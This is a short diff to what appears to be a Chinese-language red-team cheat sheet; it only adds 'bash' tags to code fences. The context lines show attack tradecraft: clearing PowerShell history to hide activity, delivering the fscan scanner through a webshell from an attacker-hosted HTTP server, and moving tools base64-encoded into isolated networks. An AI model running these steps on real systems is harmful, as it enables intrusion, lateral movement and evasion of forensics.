@@ -297,7 +297,7 @@ Remove-Item (Get-PSReadlineOption).HistorySavePath
 
 ### 场景：通过 webshell 投递 fscan 做内网扫描
 
-```
+```bash
 Step 1: 攻击机开 HTTP 服务
   python3 -m http.server 8888
 
@@ -316,7 +316,7 @@ Step 5: 清理
 
 ### 场景：不出网环境通过 base64 传工具
 
-```
+```bash
 Step 1: 攻击机编码
   base64 -w0 fscan | head -c 50000   # 确认大小，评估分块数
 
